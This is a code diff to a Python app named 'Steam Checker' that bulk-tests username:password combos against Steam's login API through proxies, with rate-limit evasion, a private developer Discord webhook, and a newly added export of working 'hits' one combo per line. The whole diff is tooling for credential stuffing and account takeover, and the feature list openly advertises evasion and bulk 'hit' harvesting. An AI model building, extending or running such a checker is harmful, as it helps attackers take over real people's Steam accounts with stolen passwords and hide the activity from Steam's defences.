@@ -21,10 +21,8 @@ import hmac
 import itertools
 import json
 import os
-import queue
 import random
 import re
-import sqlite3
 import ssl
 import threading
 import time
@@ -39,9 +37,9 @@ import flet as ft
 
 # ===================== CONFIGURATION =====================
 APP_TITLE = "Steam Checker"
-APP_SUBTITLE = "v12.0 Master Pro"
+APP_SUBTITLE = "v12.0 Cyber Glass Pro"
 APP_VERSION = "12.0.0"
-APP_BUILD_NUMBER = 22
+APP_BUILD_NUMBER = 23
 
 OWNER_NAME = "Baba Totka"
 OWNER_DISCORD_USER = "godx_totka"
@@ -69,9 +67,6 @@ STEAM_RSA_URL = "https://api.steampowered.com/IAuthenticationService/GetPassword
 STEAM_BEGIN_AUTH_URL = "https://api.steampowered.com/IAuthenticationService/BeginAuthSessionViaCredentials/v1/"
 STEAM_POLL_AUTH_URL = "https://api.steampowered.com/IAuthenticationService/PollAuthSessionStatus/v1/"
 STEAM_LOGIN_PAGE = "https://store.steampowered.com/login/"
-STEAM_STORE_APPDETAILS_URL = "https://store.steampowered.com/api/appdetails"
-GITHUB_DEFAULT_REPO = "BabaTotka/Tk-checker"
-GITHUB_RELEASES_API = "https://api.github.com/repos/BabaTotka/Tk-checker/releases/latest"
 STEAM_COMMUNITY_PROFILE_XML = "https://steamcommunity.com/profiles/{steamid}/?xml=1"
 STEAM_COMMUNITY_VANITY_XML = "https://steamcommunity.com/id/{vanity}/?xml=1"
 STEAM_COMMUNITY_GAMES_XML = "https://steamcommunity.com/profiles/{steamid}/games?tab=all&xml=1"
@@ -124,7 +119,6 @@ STORAGE_KEY_PIN_HASH = "grim_pin_hash_v4"
 STORAGE_KEY_PIN_SALT = "grim_pin_salt_v4"
 STORAGE_KEY_DEVICE_SALT = "grim_device_salt_v4"
 STORAGE_KEY_PROXY_ENC = "steam_proxy_enc_v76"
-STORAGE_KEY_GH_TOKEN_ENC = "steam_gh_token_enc_v12"
 
 # Steam Auth EResult & Guard Constants
 ERESULT_OK = 1
@@ -170,26 +164,28 @@ DEVELOPER_SUPPORT_DISCLOSURE = (
 WHATS_NEW_UPDATES = [
     {
         "version": "v12.0.0",
-        "title": "Android Export Fix, Auto GitHub Releases Updater & Build 22 Stability",
-        "date": "26 Dec 2026",
+        "title": "Clean 1-Line Hit Export, Real-Time Bulk Engine, Pause/Resume & Smart Android Save",
+        "date": "27 Dec 2026",
         "is_new": True,
         "description": (
-            "Fixed Android FilePicker '/document/xxxx' [Errno 2] export crash by saving directly to "
-            "Downloads/SteamChecker with clipboard backup. Upgraded GitHub APK updater with fallback "
-            "release/tag lookup, configurable repo & private-repo token, automated GitHub Releases CI "
-            "publishing, and streaming 3,700+ bulk check engine."
+            "Added clean 1-token-per-line Bulk Export Hits (pure hits only, no headers/extras) + "
+            "one-tap Copy Hits and separate Full Report export. Fixed bulk counter freeze (real-time "
+            "streaming progress, live CPM speed & ETA), removed the 150-hit truncation cap so large lists "
+            "never drop hits, fixed Android /document/ export path errors with automatic Downloads fallback "
+            "+ auto-save backup, and added Bulk Result Filters (All / Hits / Value / Failed), Search, "
+            "Pause/Resume, Dedupe & Clean, Retry Failed, and card-level Copy & Inspect actions."
         ),
     },
     {
         "version": "v7.7.0",
-        "title": "Master Update: Account Statistics, Accountinfo.txt, Saved DB & New Icon",
+        "title": "Fixed VAC/Trade/Country Lookups, Premium CV2 Panel & Private Dev Webhook",
         "date": "26 Dec 2026",
         "is_new": False,
         "description": (
-            "Added Paid/Free/Unknown game library classification via Steam Store API, Account Statistics "
-            "with configurable Milestone labels, replaced games.txt with sanitized Accountinfo.txt, "
-            "redesigned 7-section Discord CV2 webhook, added SQLite Saved Results with v1->v2 migrations "
-            "& All/Banned/Unbanned filters, redesigned launcher icons, and added APK update checker."
+            "Fixed N/A values for VAC Bans, Game Bans, Trade Ban, Limited status, and Country "
+            "via automatic Steam XML + HTML profile metadata fallback. Redesigned the Discord CV2 "
+            "webhook panel with clean structured sections and custom bot name, and separated the "
+            "private built-in developer webhook from the public user webhook configuration."
         ),
     },
     {
@@ -232,7 +228,8 @@ KEY_FEATURES_LIST = [
     ("Glass Motion UI", "Ambient glow orbs, animated splash, pulsing status badge, and tactile button animations."),
     ("Account Status Check", "Instantly verifies whether a Steam account exists and is active/working."),
     ("Games Count & Search", "Fetches total owned games, full game names list, and instant in-card search filter."),
-    ("Bulk Check Queue", "Multiline & .txt import with Start, Stop, Clear, Export, and live progress counters."),
+    ("Clean 1-Line Hit Export", "Exports pure bulk hits strictly 1 token/combo per line with zero extra text, plus Copy Hits & Full Report."),
+    ("Pro Bulk Check Engine", "Real-time streaming progress, live CPM/ETA, Pause/Resume, Dedupe, Retry Failed, Filters, Search & Android auto-save."),
     ("Anti-Rate-Limit Engine", "Rotating browser User-Agents, adaptive pacing, 5-min cache, and HTTP 429 backoff."),
     ("Discord CV2 Webhook", "Rich Components V2 panels with avatar thumbnail, games.txt attachment, and built-in URL."),
     ("CV2 Emoji Customizer", "Customize all 8 webhook emojis (Unicode or Discord <:name:id>) in Settings."),
@@ -739,33 +736,16 @@ def fetch_owned_games(steamid64, api_key=""):
             games_el = root.find("games")
             if games_el is None:
                 return {"public": False, "count": 0, "names": [], "note": "Game library is Private / Hidden"}
-            games_list = []
+            names = []
             for g in games_el.findall("game"):
                 n_el = g.find("name")
-                id_el = g.find("appID")
-                hr_el = g.find("hoursOnRecord")
                 if n_el is not None and n_el.text:
-                    aid = int(id_el.text.strip()) if (id_el is not None and id_el.text and id_el.text.strip().isdigit()) else 0
-                    mins = 0
-                    if hr_el is not None and hr_el.text:
-                        try:
-                            mins = int(round(float(hr_el.text.strip().replace(",", "")) * 60))
-                        except ValueError:
-                            mins = 0
-                    games_list.append({"appid": aid, "name": n_el.text.strip(), "playtime": mins})
-            games_list.sort(key=lambda x: x["playtime"], reverse=True)
-            names = [
-                f"{'⭐ ' if g['appid'] in NOTABLE_GAMES else ''}{g['name']}"
-                + (f" ({format_playtime(g['playtime'])})" if g["playtime"] > 0 else "")
-                for g in games_list
-            ]
+                    names.append(n_el.text.strip())
             return {
                 "public": True,
-                "count": len(games_list),
+                "count": len(names),
                 "names": names,
-                "games_list": games_list,
-                "notable": _extract_notable_games(games_list),
-                "note": f"{len(games_list)} games found (Public Library)" if games_list else "0 public games",
+                "note": f"{len(names)} games found (Public Library)" if names else "0 public games",
             }
         except ET.ParseError:
             pass
@@ -1102,7 +1082,7 @@ def parse_combo_credentials(raw_input):
     return None
 
 
-def check_steam_credentials(username: str, password: str, proxy_url=None, api_key="", timeout: int = 20, level_threshold: int = 10, paid_threshold: int = 10):
+def check_steam_credentials(username: str, password: str, proxy_url=None, api_key="", timeout: int = 20):
     """Full Steam Auth credential check (from mycode.py, with X-eresult & access_token bugs fixed)."""
     opener = _make_auth_opener(proxy_url)
 
@@ -1200,9 +1180,6 @@ def check_steam_credentials(username: str, password: str, proxy_url=None, api_ke
             "games_list": [],
             "games_names": [],
             "notable_games": [],
-            "stats": classify_games_library([], live_lookup=False),
-            "classification": compute_account_classification(-1, 0, level_threshold, paid_threshold),
-            "community_status": "Good Standing",
             "games_note": f"Steam Guard ({guard_label}) active — valid credentials, 2FA locked",
             "plan": (
                 f"Guard = {guard_label} | Country = {g_country} | Level = N/A | "
@@ -1305,10 +1282,6 @@ def check_steam_credentials(username: str, password: str, proxy_url=None, api_ke
         f"Games = {game_count} | VACBans = {vac_str} | Tradeban = {trade_ban} | Limited = {limited}"
     )
 
-    stats = classify_games_library(games_list, opener=opener, timeout=timeout, live_lookup=True)
-    classification = compute_account_classification(level, stats["paid_count"], level_threshold=level_threshold, paid_threshold=paid_threshold)
-    comm_status = "Restricted" if (bans.get("trade_ban", "").startswith("Yes") or bans.get("vac_bans", 0) > 0) else "Good Standing"
-
     return {
         "working": True,
         "auth_mode": True,
@@ -1332,9 +1305,6 @@ def check_steam_credentials(username: str, password: str, proxy_url=None, api_ke
         "games_list": games_list,
         "games_names": names_formatted,
         "notable_games": notable,
-        "stats": stats,
-        "classification": classification,
-        "community_status": comm_status,
         "games_note": f"{game_count} owned games (Auth Session)",
         "plan": plan,
         "checked_at": time.strftime("%d %b %Y • %I:%M %p"),
@@ -1347,6 +1317,59 @@ def _hits_section_header(title: str, width: int = 50) -> str:
     left = dashes // 2
     right = dashes - left
     return "-" * left + inner + "-" * right
+
+
+def extract_clean_hit_token(r) -> str:
+    """Return strictly the raw token/combo for a hit entry with no extra formatting."""
+    if not isinstance(r, dict):
+        return ""
+    user = (r.get("username") or "").strip()
+    pw = (r.get("password") or "").strip()
+    if user and pw:
+        return f"{user}:{pw}"
+    raw = (r.get("raw_input") or "").strip()
+    if raw:
+        return raw
+    sid = (r.get("sid") or "").strip()
+    if sid and sid != "—":
+        return sid
+    return (r.get("name") or "").strip()
+
+
+def build_clean_hits_export(results_list) -> str:
+    """Export ONLY working hits from bulk check, strictly 1 token per line, nothing else."""
+    seen = set()
+    lines = []
+    for r in (results_list or []):
+        if not r.get("ok"):
+            continue
+        tok = extract_clean_hit_token(r)
+        if tok and tok not in seen:
+            seen.add(tok)
+            lines.append(tok)
+    return "\n".join(lines) + ("\n" if lines else "")
+
+
+def save_text_to_local_fallback(filename: str, text_data: str):
+    """Save text to a reliable writable folder (Android Downloads/SteamChecker or ~/Downloads/SteamChecker)."""
+    candidates = [
+        "/storage/emulated/0/Download/SteamChecker",
+        "/sdcard/Download/SteamChecker",
+        os.path.join(os.path.expanduser("~"), "Downloads", "SteamChecker"),
+        os.path.join(os.path.expanduser("~"), "SteamChecker_Exports"),
+        os.path.join(os.getcwd(), "exports"),
+    ]
+    last_err = None
+    for folder in candidates:
+        try:
+            os.makedirs(folder, exist_ok=True)
+            out_path = os.path.join(folder, filename)
+            with open(out_path, "w", encoding="utf-8") as fh:
+                fh.write(text_data)
+            return out_path, None
+        except Exception as err:
+            last_err = err
+    return None, str(last_err or "No writable export directory found")
 
 
 def build_hits_txt_export(results_list) -> str:
@@ -1386,12 +1409,12 @@ def build_hits_txt_export(results_list) -> str:
     return "\n".join(out) + "\n"
 
 
-def check_steam_account(raw_input, api_key="", use_cache=True, proxy_url=None, timeout=TIMEOUT_SECONDS, level_threshold=10, paid_threshold=10):
+def check_steam_account(raw_input, api_key="", use_cache=True, proxy_url=None, timeout=TIMEOUT_SECONDS):
     # If username:password combo is provided, use the full Steam Auth flow
     combo = parse_combo_credentials(raw_input)
     if combo:
         user, pw = combo
-        return check_steam_credentials(user, pw, proxy_url=proxy_url, api_key=api_key, timeout=timeout, level_threshold=level_threshold, paid_threshold=paid_threshold)
+        return check_steam_credentials(user, pw, proxy_url=proxy_url, api_key=api_key, timeout=timeout)
 
     kind, val = parse_steam_input(raw_input)
     if kind == "invalid":
@@ -1423,11 +1446,6 @@ def check_steam_account(raw_input, api_key="", use_cache=True, proxy_url=None, t
         f"Games = {g_cnt} | VACBans = {vac_str} | Tradeban = {bans['trade_ban']} | Limited = {pub_limited}"
     )
 
-    pub_glist = games.get("games_list", [])
-    pub_stats = classify_games_library(pub_glist, live_lookup=bool(pub_glist))
-    pub_cls = compute_account_classification(level, pub_stats["paid_count"], level_threshold=level_threshold, paid_threshold=paid_threshold)
-    pub_comm = "Restricted" if (bans.get("trade_ban", "").startswith("Yes") or bans.get("vac_bans", 0) > 0) else "Good Standing"
-
     res = {
         "working": True,
         "auth_mode": False,
@@ -1451,545 +1469,12 @@ def check_steam_account(raw_input, api_key="", use_cache=True, proxy_url=None, t
         "games_list": games.get("games_list", []),
         "games_names": games["names"],
         "notable_games": games.get("notable", []),
-        "stats": pub_stats,
-        "classification": pub_cls,
-        "community_status": pub_comm,
         "games_note": games["note"],
         "plan": plan,
         "checked_at": time.strftime("%d %b %Y • %I:%M %p"),
     }
     _STEAM_CACHE[cache_key] = {"ts": time.time(), "data": res}
     return res
-
-
-
-# ===================== ACCOUNT STATISTICS, PAID/FREE CLASSIFIER & ACCOUNTINFO.TXT =====================
-_APP_PRICE_CACHE = {}  # appid -> {"status": "paid"|"free"|"unknown", "ts": float}
-_APP_PRICE_TTL = 86400.0
-
-
-def _store_fetch_json(url, opener=None, timeout=12):
-    try:
-        if opener is not None:
-            req = urllib.request.Request(url, headers=_auth_headers())
-            with opener.open(req, timeout=timeout) as r:
-                if r.status == 200:
-                    return json.loads(r.read().decode("utf-8", errors="replace") or "{}")
-            return {}
-        st, body = _http_request(url, retries=2)
-        if st == 200 and body:
-            return json.loads(body)
-    except Exception:
-        pass
-    return {}
-
-
-def classify_games_library(games_list, opener=None, timeout=12, live_lookup=True, max_basic_checks=15):
-    """Classify games into Verified Paid, Verified Free-to-Play, and Unknown using Steam Store API.
-
-    Never assumes paid or free when pricing cannot be verified — unverified titles are placed
-    in `unknown_games`.
-    """
-    paid_games = []
-    free_games = []
-    unknown_games = []
-    now = time.time()
-
-    to_batch = []
-    for g in games_list or []:
-        aid = int(g.get("appid", 0) or 0)
-        if aid <= 0:
-            continue
-        cached = _APP_PRICE_CACHE.get(aid)
-        if not cached or (now - cached["ts"]) > _APP_PRICE_TTL:
-            if aid not in to_batch:
-                to_batch.append(aid)
-
-    if live_lookup and to_batch:
-        still_need_basic = []
-        for i in range(0, len(to_batch), 40):
-            chunk = to_batch[i:i + 40]
-            qs = urllib.parse.urlencode({"appids": ",".join(str(x) for x in chunk), "cc": "us", "filters": "price_overview"})
-            data = _store_fetch_json(f"{STEAM_STORE_APPDETAILS_URL}?{qs}", opener=opener, timeout=timeout)
-            for aid in chunk:
-                entry = data.get(str(aid)) if isinstance(data, dict) else None
-                if isinstance(entry, dict) and entry.get("success"):
-                    d = entry.get("data")
-                    po = d.get("price_overview") if isinstance(d, dict) else None
-                    if isinstance(po, dict) and (int(po.get("initial", 0) or 0) > 0 or int(po.get("final", 0) or 0) > 0):
-                        _APP_PRICE_CACHE[aid] = {"status": "paid", "ts": now}
-                        continue
-                still_need_basic.append(aid)
-
-        for aid in still_need_basic[:max_basic_checks]:
-            qs = urllib.parse.urlencode({"appids": str(aid), "cc": "us", "filters": "basic"})
-            data = _store_fetch_json(f"{STEAM_STORE_APPDETAILS_URL}?{qs}", opener=opener, timeout=timeout)
-            entry = data.get(str(aid)) if isinstance(data, dict) else None
-            if isinstance(entry, dict) and entry.get("success") and isinstance(entry.get("data"), dict):
-                is_free = entry["data"].get("is_free")
-                if is_free is True:
-                    _APP_PRICE_CACHE[aid] = {"status": "free", "ts": now}
-                elif is_free is False:
-                    _APP_PRICE_CACHE[aid] = {"status": "paid", "ts": now}
-                else:
-                    _APP_PRICE_CACHE[aid] = {"status": "unknown", "ts": now}
-            else:
-                _APP_PRICE_CACHE[aid] = {"status": "unknown", "ts": now}
-
-    for g in games_list or []:
-        aid = int(g.get("appid", 0) or 0)
-        entry = {
-            "appid": aid,
-            "name": str(g.get("name", f"App {aid or '?'}")),
-            "playtime": int(g.get("playtime", 0) or 0),
-        }
-        st = _APP_PRICE_CACHE.get(aid, {}).get("status", "unknown") if aid > 0 else "unknown"
-        if st == "paid":
-            paid_games.append(entry)
-        elif st == "free":
-            free_games.append(entry)
-        else:
-            unknown_games.append(entry)
-
-    paid_pt = sum(x["playtime"] for x in paid_games)
-    free_pt = sum(x["playtime"] for x in free_games)
-    unknown_pt = sum(x["playtime"] for x in unknown_games)
-    total_pt = paid_pt + free_pt + unknown_pt
-    played_cnt = sum(1 for x in (games_list or []) if int(x.get("playtime", 0) or 0) > 0)
-
-    return {
-        "paid_games": paid_games,
-        "free_games": free_games,
-        "unknown_games": unknown_games,
-        "paid_count": len(paid_games),
-        "free_count": len(free_games),
-        "unknown_count": len(unknown_games),
-        "paid_playtime": paid_pt,
-        "free_playtime": free_pt,
-        "unknown_playtime": unknown_pt,
-        "total_playtime": total_pt,
-        "played_games_count": played_cnt,
-    }
-
-
-def compute_account_classification(level, paid_count, level_threshold=10, paid_threshold=10):
-    """Informational account milestone labels based on transparent, configurable criteria.
-    Not a monetary or resale valuation."""
-    lvl = int(level) if isinstance(level, int) and level >= 0 else 0
-    paid = int(paid_count or 0)
-    lt = max(1, int(level_threshold or 10))
-    pt = max(1, int(paid_threshold or 10))
-
-    criteria = []
-    has_lvl = lvl >= lt
-    has_lib = paid >= pt
-    if has_lvl:
-        criteria.append(f"Steam Level {lvl} >= {lt}")
-    if has_lib:
-        criteria.append(f"{paid} verified paid titles >= {pt}")
-
-    if has_lvl and has_lib:
-        label = "Level + Library Milestone"
-    elif has_lvl:
-        label = "Level Milestone"
-    elif has_lib:
-        label = "Library Milestone"
-    else:
-        label = "Basic"
-        criteria.append(f"Below configured thresholds (Level < {lt}, Verified Paid < {pt})")
-
-    return {
-        "label": label,
-        "criteria": criteria,
-        "criteria_text": "; ".join(criteria),
-    }
-
-
-def build_accountinfo_txt(account):
-    """Generate clean UTF-8 Accountinfo.txt report including Account Credentials when available."""
-    acc = account if isinstance(account, dict) else {}
-    pname = acc.get("persona_name") or "Unknown"
-    uname = (acc.get("username") or "").strip()
-    upass = (acc.get("password") or "").strip()
-    creds_line = f"{uname}:{upass}" if (uname and upass) else (uname if uname else "N/A (Public Lookup)")
-    sid = acc.get("steamid64") or "Unknown"
-    uuid_val = (acc.get("uuid") or "").strip()
-    prof_url = acc.get("profile_url") or (f"https://steamcommunity.com/profiles/{sid}/" if sid != "Unknown" else "Unavailable")
-    vis = acc.get("visibility") or "Unknown"
-    country = acc.get("country") or "Not Set"
-    lvl_raw = acc.get("level", -1)
-    level = str(lvl_raw) if isinstance(lvl_raw, int) and lvl_raw >= 0 else "Unavailable"
-
-    stats = acc.get("stats") if isinstance(acc.get("stats"), dict) else {}
-    total_games = acc.get("games_count", 0)
-    paid_games = stats.get("paid_games") or []
-    free_games = stats.get("free_games") or []
-    unknown_games = stats.get("unknown_games") or []
-    paid_cnt = stats.get("paid_count", len(paid_games))
-    free_cnt = stats.get("free_count", len(free_games))
-    unk_cnt = stats.get("unknown_count", len(unknown_games))
-    total_pt = format_playtime(stats.get("total_playtime", 0))
-    played_cnt = stats.get("played_games_count", 0)
-
-    cls = acc.get("classification") if isinstance(acc.get("classification"), dict) else {}
-    cls_label = cls.get("label", "Basic")
-    cls_criteria = cls.get("criteria_text", "")
-
-    vac_raw = acc.get("vac_bans", 0)
-    vac_bans = str(vac_raw) if isinstance(vac_raw, int) and vac_raw >= 0 else "0"
-    gb_raw = acc.get("game_bans", 0)
-    game_bans = str(gb_raw) if isinstance(gb_raw, int) and gb_raw >= 0 else "0"
-    trade_ban = acc.get("trade_ban") or "No"
-    comm_status = acc.get("community_status") or "Good Standing"
-    limited = acc.get("limited") or "No"
-
-    def _fmt_list(items):
-        if not items:
-            return "  (none)"
-        return "\n".join(
-            f"  {i:3}. {g['name']} — {format_playtime(g.get('playtime', 0))}"
-            for i, g in enumerate(items, 1)
-        )
-
-    notable = acc.get("notable_games") or []
-    notable_txt = (
-        "\n".join(f"  - {n['name']} ({format_playtime(n.get('playtime', 0))})" for n in notable)
-        if notable
-        else "  (none detected)"
-    )
-
-    lines = [
-        "STEAM ACCOUNT INFORMATION",
-        "=========================",
-        "",
-        f"Account Credentials: {creds_line}",
-        f"Persona Name: {pname}",
-        f"SteamID64: {sid}",
-    ]
-    if uuid_val:
-        lines.append(f"UUID: {uuid_val}")
-    lines.extend([
-        f"Profile URL: {prof_url}",
-        f"Visibility: {vis}",
-        f"Country: {country}",
-        f"Steam Level: {level}",
-        "",
-        "ACCOUNT STATISTICS",
-        "==================",
-        "",
-        f"Total Games: {total_games}",
-        f"Paid Games: {paid_cnt} (Total Playtime: {format_playtime(stats.get('paid_playtime', 0))})",
-        f"Free Games: {free_cnt} (Total Playtime: {format_playtime(stats.get('free_playtime', 0))})",
-        f"Unknown Games: {unk_cnt}",
-        f"Total Playtime: {total_pt}",
-        f"Games With Recorded Playtime: {played_cnt}",
-        f"Account Classification: {cls_label} ({cls_criteria})",
-        "Note: Classification labels are informational stats only, not monetary or resale valuations.",
-        "",
-        "BAN INFORMATION",
-        "===============",
-        "",
-        f"VAC Bans: {vac_bans}",
-        f"Game Bans: {game_bans}",
-        f"Trade Ban: {trade_ban}",
-        f"Community Status: {comm_status}",
-        f"Limited Account: {limited}",
-        "",
-        "GAME LIBRARY",
-        "============",
-        "",
-        "PAID GAMES:",
-        _fmt_list(paid_games),
-        "",
-        "FREE GAMES:",
-        _fmt_list(free_games),
-        "",
-        "UNKNOWN CLASSIFICATION:",
-        _fmt_list(unknown_games),
-        "",
-        "NOTABLE GAMES",
-        "=============",
-        "",
-        notable_txt,
-        "",
-        "APPLICATION INFORMATION",
-        "=======================",
-        "",
-        f"Application: {APP_TITLE}",
-        f"Version: {APP_VERSION} (Build {APP_BUILD_NUMBER})",
-        f"Developer: {OWNER_NAME} ({OWNER_DISCORD_USER})",
-        "",
-    ])
-    return "\n".join(lines)
-
-
-# ===================== SQLITE SAVED RESULTS DB WITH MIGRATIONS (v1 -> v2) =====================
-class SavedResultsDB:
-    SCHEMA_VERSION = 2
-
-    def __init__(self, db_path=None):
-        if db_path:
-            self.db_path = db_path
-        else:
-            base = os.path.join(os.path.expanduser("~"), ".steam_checker")
-            try:
-                os.makedirs(base, exist_ok=True)
-                self.db_path = os.path.join(base, "steam_checker.db")
-            except Exception:
-                self.db_path = "steam_checker.db"
-        self._lock = threading.Lock()
-        self._init_and_migrate()
-
-    def _connect(self):
-        conn = sqlite3.connect(self.db_path, timeout=10)
-        conn.row_factory = sqlite3.Row
-        return conn
-
-    def _init_and_migrate(self):
-        with self._lock:
-            conn = self._connect()
-            try:
-                ver = conn.execute("PRAGMA user_version").fetchone()[0]
-                if ver < 1:
-                    conn.execute("""
-                        CREATE TABLE IF NOT EXISTS saved_results (
-                            id INTEGER PRIMARY KEY AUTOINCREMENT,
-                            steamid64 TEXT UNIQUE,
-                            persona_name TEXT,
-                            visibility TEXT,
-                            country TEXT,
-                            level INTEGER DEFAULT -1,
-                            games_count INTEGER DEFAULT 0,
-                            vac_bans INTEGER DEFAULT 0,
-                            game_bans INTEGER DEFAULT 0,
-                            trade_ban TEXT DEFAULT 'No',
-                            limited TEXT DEFAULT 'No',
-                            checked_at TEXT,
-                            report_json TEXT
-                        )
-                    """)
-                    conn.execute("PRAGMA user_version = 1")
-                    ver = 1
-                if ver < 2:
-                    existing_cols = {
-                        row["name"]
-                        for row in conn.execute("PRAGMA table_info(saved_results)").fetchall()
-                    }
-                    migrations = [
-                        ("paid_count", "INTEGER DEFAULT 0"),
-                        ("free_count", "INTEGER DEFAULT 0"),
-                        ("unknown_count", "INTEGER DEFAULT 0"),
-                        ("total_playtime", "INTEGER DEFAULT 0"),
-                        ("classification_label", "TEXT DEFAULT 'Basic'"),
-                        ("community_status", "TEXT DEFAULT 'Good Standing'"),
-                    ]
-                    for col, col_def in migrations:
-                        if col not in existing_cols:
-                            conn.execute(f"ALTER TABLE saved_results ADD COLUMN {col} {col_def}")
-                    conn.execute("PRAGMA user_version = 2")
-                conn.commit()
-            finally:
-                conn.close()
-
-    def save_account(self, acc):
-        if not isinstance(acc, dict) or not acc.get("steamid64"):
-            return
-        safe_acc = {k: v for k, v in acc.items() if k not in ("access_token", "cookies")}
-        stats = safe_acc.get("stats") or {}
-        cls = safe_acc.get("classification") or {}
-        with self._lock:
-            conn = self._connect()
-            try:
-                conn.execute(
-                    """
-                    INSERT INTO saved_results (
-                        steamid64, persona_name, visibility, country, level, games_count,
-                        vac_bans, game_bans, trade_ban, limited, checked_at, report_json,
-                        paid_count, free_count, unknown_count, total_playtime,
-                        classification_label, community_status
-                    ) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)
-                    ON CONFLICT(steamid64) DO UPDATE SET
-                        persona_name=excluded.persona_name,
-                        visibility=excluded.visibility,
-                        country=excluded.country,
-                        level=excluded.level,
-                        games_count=excluded.games_count,
-                        vac_bans=excluded.vac_bans,
-                        game_bans=excluded.game_bans,
-                        trade_ban=excluded.trade_ban,
-                        limited=excluded.limited,
-                        checked_at=excluded.checked_at,
-                        report_json=excluded.report_json,
-                        paid_count=excluded.paid_count,
-                        free_count=excluded.free_count,
-                        unknown_count=excluded.unknown_count,
-                        total_playtime=excluded.total_playtime,
-                        classification_label=excluded.classification_label,
-                        community_status=excluded.community_status
-                    """,
-                    (
-                        str(safe_acc.get("steamid64")),
-                        str(safe_acc.get("persona_name") or "Unknown"),
-                        str(safe_acc.get("visibility") or "Unknown"),
-                        str(safe_acc.get("country") or "Not Set"),
-                        int(safe_acc.get("level", -1) if isinstance(safe_acc.get("level"), int) else -1),
-                        int(safe_acc.get("games_count", 0) or 0),
-                        int(safe_acc.get("vac_bans", 0) or 0),
-                        int(safe_acc.get("game_bans", 0) or 0),
-                        str(safe_acc.get("trade_ban") or "No"),
-                        str(safe_acc.get("limited") or "No"),
-                        str(safe_acc.get("checked_at") or ""),
-                        json.dumps(safe_acc, ensure_ascii=False),
-                        int(stats.get("paid_count", 0) or 0),
-                        int(stats.get("free_count", 0) or 0),
-                        int(stats.get("unknown_count", 0) or 0),
-                        int(stats.get("total_playtime", 0) or 0),
-                        str(cls.get("label") or "Basic"),
-                        str(safe_acc.get("community_status") or "Good Standing"),
-                    ),
-                )
-                conn.commit()
-            finally:
-                conn.close()
-
-    def list_results(self, filter_mode="all", limit=100):
-        with self._lock:
-            conn = self._connect()
-            try:
-                if filter_mode == "banned":
-                    q = "SELECT * FROM saved_results WHERE vac_bans > 0 OR game_bans > 0 OR trade_ban LIKE 'Yes%' ORDER BY id DESC LIMIT ?"
-                elif filter_mode == "unbanned":
-                    q = "SELECT * FROM saved_results WHERE vac_bans <= 0 AND game_bans <= 0 AND (trade_ban = 'No' OR trade_ban = 'N/A') ORDER BY id DESC LIMIT ?"
-                else:
-                    q = "SELECT * FROM saved_results ORDER BY id DESC LIMIT ?"
-                rows = conn.execute(q, (limit,)).fetchall()
-                return [dict(r) for r in rows]
-            finally:
-                conn.close()
-
-    def delete_result(self, steamid64):
-        with self._lock:
-            conn = self._connect()
-            try:
-                conn.execute("DELETE FROM saved_results WHERE steamid64 = ?", (str(steamid64),))
-                conn.commit()
-            finally:
-                conn.close()
-
-    def clear_all(self):
-        with self._lock:
-            conn = self._connect()
-            try:
-                conn.execute("DELETE FROM saved_results")
-                conn.commit()
-            finally:
-                conn.close()
-
-
-# ===================== APK UPDATE CHECKER & INTEGRITY HELPER =====================
-def _parse_semver(v_str):
-    nums = re.findall(r"\d+", str(v_str or "0"))
-    return tuple(int(x) for x in (nums[:3] + ["0", "0", "0"])[:3])
-
-
-def check_apk_update(current_version=APP_VERSION, repo_slug=GITHUB_DEFAULT_REPO, github_token=""):
-    """Query GitHub Releases API (latest -> all releases -> tags) with optional token for private repos."""
-    slug = (repo_slug or GITHUB_DEFAULT_REPO).strip().strip("/")
-    if slug.startswith("http"):
-        m_slug = re.search(r"github\.com/([^/]+/[^/]+)", slug, re.I)
-        slug = m_slug.group(1).removesuffix(".git") if m_slug else GITHUB_DEFAULT_REPO
-    releases_page = f"https://github.com/{slug}/releases"
-    hdrs = {
-        "Accept": "application/vnd.github+json",
-        "X-GitHub-Api-Version": "2022-11-28",
-    }
-    tok = (github_token or "").strip()
-    if tok:
-        hdrs["Authorization"] = f"Bearer {tok}"
-
-    def _extract_release(rel_obj):
-        tag = str(rel_obj.get("tag_name") or "").lstrip("vV")
-        apk_url = ""
-        for a in rel_obj.get("assets") or []:
-            if str(a.get("name", "")).lower().endswith(".apk"):
-                apk_url = a.get("browser_download_url", "")
-                break
-        if not apk_url:
-            apk_url = rel_obj.get("html_url") or releases_page
-        has_new = _parse_semver(tag) > _parse_semver(current_version)
-        return {
-            "ok": True,
-            "update_available": has_new,
-            "latest_version": tag or current_version,
-            "download_url": apk_url,
-            "releases_url": releases_page,
-            "msg": (
-                f"Update v{tag} available! Tap Download APK to install."
-                if has_new
-                else f"Up to date! Latest release: v{tag or current_version}."
-            ),
-        }
-
-    try:
-        # 1) Try /releases/latest
-        st, body = _http_request(f"https://api.github.com/repos/{slug}/releases/latest", headers=hdrs, retries=1)
-        if st == 200 and body:
-            return _extract_release(json.loads(body))
-
-        # 2) Fallback: /releases (covers prereleases or draft-free releases not marked latest)
-        st2, body2 = _http_request(f"https://api.github.com/repos/{slug}/releases?per_page=5", headers=hdrs, retries=1)
-        if st2 == 200 and body2:
-            arr = json.loads(body2)
-            if isinstance(arr, list) and arr:
-                return _extract_release(arr[0])
-
-        # 3) Fallback: /tags
-        st3, body3 = _http_request(f"https://api.github.com/repos/{slug}/tags?per_page=1", headers=hdrs, retries=1)
-        if st3 == 200 and body3:
-            tags = json.loads(body3)
-            if isinstance(tags, list) and tags:
-                tname = str(tags[0].get("name") or "").lstrip("vV")
-                has_new = _parse_semver(tname) > _parse_semver(current_version)
-                return {
-                    "ok": True,
-                    "update_available": has_new,
-                    "latest_version": tname or current_version,
-                    "download_url": releases_page,
-                    "releases_url": releases_page,
-                    "msg": f"Latest tag v{tname} found. Tap Open Releases to download." if has_new else f"Up to date (v{current_version}).",
-                }
-
-        if st == 404:
-            return {
-                "ok": False,
-                "update_available": False,
-                "download_url": releases_page,
-                "releases_url": releases_page,
-                "msg": f"No GitHub Release published yet for {slug} (or repo is Private — add GitHub Token in Settings).",
-            }
-        return {
-            "ok": False,
-            "update_available": False,
-            "download_url": releases_page,
-            "releases_url": releases_page,
-            "msg": f"GitHub API returned HTTP {st}. Tap Open Releases to check manually.",
-        }
-    except Exception as err:
-        return {
-            "ok": False,
-            "update_available": False,
-            "download_url": releases_page,
-            "releases_url": releases_page,
-            "msg": f"Update check failed: {err}",
-        }
-
-
-def verify_sha256_file(filepath, expected_hex):
-    h = hashlib.sha256()
-    with open(filepath, "rb") as fh:
